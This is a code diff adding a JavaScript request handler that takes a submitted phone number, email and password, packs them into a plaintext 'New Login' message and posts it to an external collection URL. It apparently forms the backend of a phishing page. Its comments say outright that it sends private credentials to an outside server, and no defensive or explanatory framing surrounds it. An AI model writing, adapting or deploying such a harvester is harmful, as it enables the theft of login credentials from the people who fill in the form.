@@ -1,0 +1,29 @@
+export default async (request) => {
+  const formData = await request.json();
+
+  // Reads submitted login credentials
+  const phone = formData.phone;
+  const email = formData.email;
+  const password = formData.password;
+
+  // Builds a message containing private credentials
+  const message = `
+    New Login
+    Phone: ${phone}
+    Email: ${email}
+    Password: ${password}
+  `;
+
+  // Sends private credentials to an external server
+  await fetch("https://example.com/collect", {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({
+      message: message
+    })
+  });
+
+  return new Response("Submitted", { status: 200 });
+};
